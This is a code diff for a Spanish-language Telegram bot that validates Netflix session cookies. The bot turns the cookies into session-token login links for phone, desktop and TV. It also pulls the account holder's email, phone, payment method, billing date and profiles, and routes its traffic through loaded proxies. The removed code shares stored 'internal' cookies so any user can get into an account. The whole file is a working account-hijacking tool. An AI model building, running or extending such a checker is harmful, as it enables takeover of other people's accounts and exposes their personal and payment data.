-            for line in lines:
-                parts = line.split()
-                if len(parts) >= 7:
-                    cookie_name = parts[5]
-                    cookie_value = parts[6]
 
-                    if cookie_name == 'NetflixId':
-                        netflix_id = cookie_value
-                    elif cookie_name == 'SecureNetflixId':
-                        secure_netflix_id = cookie_value
+async def check_cookie(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Maneja el mensaje de verificación de cookie"""
+    user_id = update.effective_user.id
+    now = time.time()
+    
+    # Control de spam
+    if user_id in user_requests:
+        user_requests[user_id] = [t for t in user_requests[user_id] if now - t < SPAM_WINDOW]
+        if len(user_requests[user_id]) >= SPAM_THRESHOLD:
+            await update.message.reply_text("⚠️ Demasiadas peticiones. Espera un momento.")
+            return
+        user_requests[user_id].append(now)
+    else:
+        user_requests[user_id] = [now]
+    
+    # Obtener el texto del mensaje
+    cookie_text = update.message.text.strip()
+    
+    if not cookie_text:
+        await update.message.reply_text("📝 Por favor, envía tus cookies.")
+        return
+    
+    # Mostrar mensaje de procesamiento
+    processing_msg = await update.message.reply_text("🔍 Verificando cookie...")
+    
+    try:
+        # Parsear las cookies
+        cookies = parse_cookies(cookie_text)
+        
+        if not cookies:
+            await processing_msg.edit_text("❌ No se pudieron parsear las cookies. Formato inválido.")
+            return
+        
+        # Extraer NetflixId
+        netflix_id = extract_nftoken(cookies)
+        if not netflix_id:
+            await processing_msg.edit_text("❌ No se encontró NetflixId en las cookies.")
+            return
+        
+        # Generar nftokens para diferentes dispositivos
+        mobile_token = await generate_nftoken(netflix_id, "mobile")
+        desktop_token = await generate_nftoken(netflix_id, "desktop")
+        tv_token = await generate_nftoken(netflix_id, "tv")
+        
+        # Construir URLs de sesión
+        mobile_url = f"https://www.netflix.com/browse?token={mobile_token}" if mobile_token else "No disponible"
+        desktop_url = f"https://www.netflix.com/browse?token={desktop_token}" if desktop_token else "No disponible"
+        tv_url = f"https://www.netflix.com/tv?token={tv_token}" if tv_token else "No disponible"
+        
+        # Obtener detalles de la cuenta
+        account_info = await fetch_account_details(cookies, desktop_token or mobile_token)
+        
+        # Obtener lista de perfiles
+        profiles = await get_profiles(cookies, desktop_token or mobile_token)
+        
+        # Construir mensaje de respuesta
+        response = "✅ **Cookie Válida**\n\n"
+        response += f"📱 *Móvil:* {mobile_url}\n"
+        response += f"🖥️ *Escritorio:* {desktop_url}\n"
+        response += f"📺 *TV:* {tv_url}\n\n"
+        
+        if account_info:
+            response += "**Detalles de la Cuenta:**\n"
+            response += f"👤 *Nombre:* {account_info.get('profile_name', 'N/A')}\n"
+            response += f"📧 *Email:* {account_info.get('email', 'N/A')}\n"
+            response += f"🌍 *País:* {account_info.get('country', 'N/A')}\n"
+            response += f"💳 *Plan:* {account_info.get('plan_type', 'N/A')}\n"
+            response += f"💰 *Precio:* {account_info.get('plan_price', 'N/A')}\n"
+            response += f"🎬 *Calidad:* {account_info.get('video_quality', 'N/A')}\n"
+            response += f"📺 *Streams:* {account_info.get('max_streams', 'N/A')}\n"
+            response += f"💳 *Pago:* {account_info.get('payment_method', 'N/A')}\n"
+            response += f"📞 *Teléfono:* {account_info.get('phone', 'N/A')}\n"
+            response += f"📅 *Miembro desde:* {account_info.get('member_since', 'N/A')}\n"
+            response += f"📆 *Próximo cobro:* {account_info.get('next_billing', 'N/A')}\n"
+            response += f"✉️ *Email verificado:* {'Sí' if account_info.get('email_verified') else 'No'}\n"
+            response += f"📱 *Teléfono verificado:* {'Sí' if account_info.get('phone_verified') else 'No'}\n"
+            response += f"⏸️ *Retención de pago:* {'Sí' if account_info.get('payment_hold') else 'No'}\n"
+        else:
+            response += "\n⚠️ No se pudieron obtener todos los detalles de la cuenta.\n"
+        
+        if profiles:
+            response += "\n**Perfiles:**\n"
+            for i, profile in enumerate(profiles[:5], 1):  # Limitar a 5 perfiles
+                response += f"{i}. {profile['name']}\n"
+            if len(profiles) > 5:
+                response += f"... y {len(profiles) - 5} más\n"
+        
+        await processing_msg.edit_text(response, parse_mode='Markdown')
+        
+    except Exception as e:
+        logger.error(f"Error checking cookie: {str(e)}", exc_info=True)
+        await processing_msg.edit_text(f"❌ Error inesperado: {str(e)}")
 
-            # Si tiene ambas cookies, es un bloque válido
-            if netflix_id and secure_netflix_id:
-                valid_blocks.append(f"NetflixId={netflix_id}; SecureNetflixId={secure_netflix_id}")
-
-        if valid_blocks:
-            return random.choice(valid_blocks)
-
-    except FileNotFoundError:
-        pass
-
-    return None
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    keyboard = [
-        [InlineKeyboardButton("Ver Información", callback_data='info')],
-        [InlineKeyboardButton("Soporte", url='t.me/AXELMOLINA123345')]
-    ]
+    """Comando /start"""
+    welcome_message = (
+        "🎬 **Bienvenido al Bot Verificador de Cookies de Netflix**\n\n"
+        "Envía tus cookies en cualquier formato soportado y obtén:\n"
+        "• Validación instantánea\n"
+        "• Enlaces de sesión para móvil, escritorio y TV\n"
+        "• Detalles completos de la cuenta\n\n"
+        "**Formatos soportados:**\n"
+        "• Raw Cookie Header\n"
+        "• Netscape Export\n"
+        "• JSON Array\n"
+        "• Key=Value Pairs\n\n"
+        "¡Envía tus cookies ahora!"
+    )
+    await update.message.reply_text(welcome_message, parse_mode='Markdown')
 
-    # Verificar si existen cookies internas para mostrar el botón
-    internal_cookies_content = _load_internal_cookies()
-    if internal_cookies_content:
-        keyboard.append([InlineKeyboardButton("🍿 Cookies Internas", callback_data='internal_check')])
-
-    reply_markup = InlineKeyboardMarkup(keyboard)
-
-    try:
-        logger.info(f"📱 /start from {update.effective_user.id}")
-        await update.message.reply_text(START_TEXT, parse_mode="Markdown", reply_markup=reply_markup)
-    except Exception as e:
-        logger.error(f"Error in start: {e}")
-
-async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query
-    await query.answer()
-
-    if query.data == 'info':
-        await query.edit_message_text("ℹ️ Este bot verifica cookies de Netflix y te da acceso directo.")
-    elif query.data == 'support':
-        await query.edit_message_text("🤝 Soporte: @AXELMOLINA123345")
-    elif query.data == 'internal_check':
-        # 1. Leer las cookies internas
-        raw_cookies = _load_internal_cookies()
-
-        if not raw_cookies:
-            await query.edit_message_text("❌ No se encontró el archivo de cookies internas.")
-            return
-
-        msg = await query.edit_message_text("🔎 Usando cookie interna de respaldo...")
-
-        loop = asyncio.get_running_loop()
-
-        # 2. Construir el header usando la lógica existente
-        cookie_header = _build_cookie_header(raw_cookies)
-
-        if not cookie_header:
-            await msg.edit_text("❌ Error parseando las cookies internas.")
-            return
-
-        # 3. Generar token
-        ok, detail, nftoken = await loop.run_in_executor(None, _generate_nftoken, cookie_header)
-
-        if ok and nftoken:
-            # 4. Obtener datos de la cuenta
-            acct = await loop.run_in_executor(None, _check_netflix_cookie, cookie_header)
-
-            phone_link = f"https://www.netflix.com/unsupported?nftoken={nftoken}"
-            desktop_link = f"https://www.netflix.com/browse?nftoken={nftoken}"
-            tv_link = f"https://www.netflix.com/tv8?nftoken={nftoken}"
-
-            # --- AQUÍ ESTÁ EL CAMBIO QUE PEDISTE ---
-            acct_html = (
-                "<b>✅ Cookie Interna Válida (Respaldo)</b>\n\n"
-                "<b>Detalles de la cuenta:</b>\n"
-                f"• Nombre: {html.escape(str(acct.get('name','Desconocido')))}\n"
-                f"• Plan: {html.escape(str(acct.get('plan','Desconocido')))}\n"
-                f"• Perfiles: {html.escape(str(acct.get('profiles','Desconocido')))}\n"
-                f"• País: {html.escape(str(acct.get('country','Desconocido')))}\n"
-                f"• Correo: {html.escape(str(acct.get('email','Desconocido')))}\n\n"
-                "<b>Enlaces de acceso:</b>\n"
-                f"📱 Phone: <a href=\"{phone_link}\">Abrir enlace</a>\n"
-                f"🖥️ PC: <a href=\"{desktop_link}\">Abrir enlace</a>\n"
-                f"📺 TV: <a href=\"{tv_link}\">Abrir enlace</a>\n\n"
-                "🍿<b>QUÉ LO DISFRUTES MUCHO! 😎</b>"
-            )
-            # --------------------------------------
-
-            caption_text = acct_html
-
-            try:
-                await msg.reply_photo(
-                    photo="https://imgur.com/a/y86wTwb",
-                    caption=caption_text,
-                    parse_mode="HTML"
-                )
-                await msg.delete()
-            except Exception as e:
-                logger.error(f"Error enviando foto internal: {e}")
-                await msg.edit_text(caption_text, parse_mode="HTML")
-        else:
-            await msg.edit_text(f"❌ La cookie interna expiró o es inválida: {detail}")
 
 async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    keyboard = [
-        [InlineKeyboardButton("Cómo funciona", callback_data='help_info')]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    try:
-        logger.info(f"❓ /help from {update.effective_user.id}")
-        await update.message.reply_text(HELP_TEXT, reply_markup=reply_markup)
-    except Exception as e:
-        logger.error(f"Error in help: {e}")
-
-async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    try:
-        if not update.message:
-            return
-
-        user_id = update.effective_user.id
-        cookie_input = (update.message.text or "").strip()
-        logger.info(f"📨 Message from {user_id}: {len(cookie_input)} chars")
-
-        if not cookie_input:
-            await update.message.reply_text("Please paste your cookies.")
-            return
-
-        cookie_header = _build_cookie_header(cookie_input)
-        if not cookie_header:
-            await update.message.reply_text(
-                "❌ Could not parse cookies.\n\n"
-                "Paste in one of these formats:\n"
-                "• Full `Cookie:` header line\n"
-                "• Netscape format (.txt cookie file) - **both tab and space delimited**\n"
-                "• JSON array format\n"
-                "• Key=Value pairs (NetflixId=..., SecureNetflixId=..., ...)\n\n"
-                "Then send again."
-            )
-            return
-
-        preview = _safe_preview_cookie_keys(cookie_header)
-        msg = await update.message.reply_text(
-            f"🔎 Comprobando las cookies de Netflix...\n"
-        )
-
-        loop = asyncio.get_running_loop()
-        ok, detail, nftoken = await loop.run_in_executor(None, _generate_nftoken, cookie_header)
-
-        if ok and nftoken:
-            acct = await loop.run_in_executor(None, _check_netflix_cookie, cookie_header)
-
-            phone_link = f"https://www.netflix.com/unsupported?nftoken={nftoken}"
-            desktop_link = f"https://www.netflix.com/browse?nftoken={nftoken}"
-            tv_link = f"https://www.netflix.com/tv8?nftoken={nftoken}"
-
-            # --- AQUÍ PONES LA URL DE TU IMAGEN ---
-            IMAGE_URL = "https://imgur.com/a/y86wTwb"
-            # ---------------------------------------
-
-            status_line = "Verificación: La API de tokens devolvió un nftoken válido."
-
-            acct_html = (
-                "<b>Detalles de la cuenta:</b>\n"
-                f"• Nombre: {html.escape(str(acct.get('name','Desconocido')))}\n"
-                f"• Plan: {html.escape(str(acct.get('plan','Desconocido')))}\n"
-                f"• Perfiles: {html.escape(str(acct.get('profiles','Desconocido')))}\n"
-                f"• País: {html.escape(str(acct.get('country','Desconocido')))}\n"
-                f"• Correo: {html.escape(str(acct.get('email','Desconocido')))}"
-            )
-
-            caption_text = (
-                "✅ Se ha detectado una cookie válida.\n\n"
-                "Enlaces de inicio de sesión:\n"
-                f"📱 Phone: <a href=\"{phone_link}\">Abrir enlace</a>\n"
-                f"🖥️ PC: <a href=\"{desktop_link}\">Abrir enlace</a>\n"
-                f"📺 TV: <a href=\"{tv_link}\">Abrir enlace</a>\n\n"
-                f"{status_line}\n"
-                f"{acct_html}"
-            )
-
-            try:
-                # Intentamos enviar la imagen con el texto como descripción (caption)
-                await msg.reply_photo(
-                    photo=IMAGE_URL,
-                    caption=caption_text,
-                    parse_mode="HTML",
-                    disable_notification=True
-                )
-                # Borramos el mensaje de "Verificando..." porque ya respondimos con la foto
-                await msg.delete()
-            except Exception as e:
-                logger.error(f"Error enviando foto: {e}")
-                # Si falla por alguna razón, enviamos solo el texto
-                await msg.edit_text(caption_text, parse_mode="HTML")
-
-            logger.info(f"✅ Cookie validation successful for {user_id}")
-        else:
-            await msg.edit_text(f"❌ {detail}")
-            logger.warning(f"❌ Cookie validation failed for {user_id}: {detail}")
-    except Exception as e:
-        logger.error(f"Error in handle_cookie_text: {e}", exc_info=True)
-        try:
-            await update.message.reply_text(f"❌ Error processing request")
-        except:
-            pass
+    """Comando /help"""
+    help_message = (
+        "📖 **Ayuda del Bot**\n\n"
+        "**Cómo usar:**\n"
+        "1. Envía tus cookies de Netflix\n"
+        "2. El bot las verificará automáticamente\n"
+        "3. Recibirás los resultados con enlaces y detalles\n\n"
+        "**Formatos aceptados:**\n"
+        "• `Cookie: NetflixId=xxx; SecureNetflixId=yyy`\n"
+        "• Formato Netscape (.netflix.com TRUE / ...)\n"
+        "• JSON: [{\"name\": \"NetflixId\", \"value\": \"xxx\"}]\n"
+        "• Clave=Valor: NetflixId=xxx; SecureNetflixId=yyy\n\n"
+        "**Información obtenida:**\n"
+        "• Estado de la cookie\n"
+        "• Enlaces de sesión (móvil, escritorio, TV)\n"
+        "• Nombre del perfil\n"
+        "• Plan de suscripción\n"
+        "• Calidad de video máxima\n"
+        "• Número de streams simultáneos\n"
+        "• Métodos de pago\n"
+        "• Y más...\n\n"
+        "¡Diviértete viendo Netflix!"
+    )
+    await update.message.reply_text(help_message, parse_mode='Markdown')
 
 
-# --- NUEVA ARQUITECTURA ASÍNCRONA CON FASTAPI ---
-app_fastapi = FastAPI()
+async def health_check(request):
+    """Endpoint de salud para Flask"""
+    return {
+        'status': 'healthy',
+        'timestamp': datetime.now(timezone.utc).isoformat(),
+        'bot_active': True
+    }
 
-@app_fastapi.get("/health")
-async def health_check():
-    return {"status": "healthy", "timestamp": time.time()}
 
-# Aplicación de Telegram
-application = None
-
-async def main():
-    global application
+def run_flask_server():
+    """Ejecuta el servidor Flask en un hilo separado"""
+    from flask import Flask, jsonify
     
-    logger.info("=" * 60)
-    logger.info("🤖 NETFLIX COOKIE CHECKER BOT (Modernized)")
-    logger.info("=" * 60)
-
-    if not BOT_TOKEN:
-        logger.error("❌ BOT_TOKEN not set!")
-        return
-
-    try:
-        logger.info("🏗️ Building application...")
-        application = ApplicationBuilder().token(BOT_TOKEN).build()
-
-        logger.info("✅ Application built successfully")
-        logger.info("📌 Adding handlers...")
-
-        application.add_handler(CommandHandler("start", start))
-        application.add_handler(CommandHandler("help", help_command))
-        application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_cookie_text))
-        application.add_handler(CallbackQueryHandler(button_handler))
-
-        logger.info("✅ Handlers registered")
-        logger.info("🚀 Starting polling...\n")
-
-        # Run polling without signal handling issues
-        await application.initialize()
-        await application.start()
-        
-        # Iniciar polling en segundo plano
-        async with application:
-            await application.updater.start_polling(
-                allowed_updates=Update.ALL_TYPES
-            )
-            
-            # Mantener el proceso vivo
-            while True:
-                await asyncio.sleep(1)
-                
-    except Exception as e:
-        logger.error(f"❌ Bot error: {e}", exc_info=True)
-    finally:
-        if application:
-            await application.stop()
-            await application.shutdown()
-        logger.info("🛑 Bot stopped")
-
-# Ejecutar FastAPI y el Bot en paralelo
-async def run_server_and_bot():
-    import uvicorn
+    app = Flask(__name__)
     
-    config = uvicorn.Config(app_fastapi, host="0.0.0.0", port=PORT)
-    server = uvicorn.Server(config)
+    @app.route('/')
+    def index():
+        return jsonify({
+            'message': 'Netflix Cookie Checker Bot',
+            'version': '1.0',
+            'endpoints': ['/health']
+        })
     
-    # Iniciar servidor web
-    server_task = asyncio.create_task(server.serve())
+    @app.route('/health')
+    def health():
+        return jsonify({
+            'status': 'ok',
+            'uptime': 'running'
+        })
     
-    # Iniciar bot
-    bot_task = asyncio.create_task(main())
-    
-    # Esperar a que termine uno de los dos (o Ctrl+C)
-    try:
-        await asyncio.gather(server_task, bot_task)
-    except KeyboardInterrupt:
-        logger.info("🛑 Keyboard interrupt")
-        server.should_exit = True
-        await bot_task
+    app.run(host='0.0.0.0', port=PORT, threaded=True)
 
-if __name__ == "__main__":
-    asyncio.run(run_server_and_bot())
+
+def main():
+    """Función principal para iniciar el bot"""
+    # Cargar proxies
+    proxies = load_proxies()
+    logger.info(f"Cargados {len(proxies)} proxies")
+    
+    # Iniciar servidor Flask en un hilo separado
+    flask_thread = threading.Thread(target=run_flask_server, daemon=True)
+    flask_thread.start()
+    logger.info("Servidor Flask iniciado")
+    
+    # Configurar el bot de Telegram
+    application = ApplicationBuilder().token(BOT_TOKEN).build()
+    
+    # Handlers
+    application.add_handler(CommandHandler('start', start))
+    application.add_handler(CommandHandler('help', help_command))
+    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, check_cookie))
+    
+    # Iniciar el polling
+    logger.info("Bot iniciado en modo polling")
+    application.run_polling(allowed_updates=Update.ALL_TYPES)
+
+
+if __name__ == '__main__':
+    main()
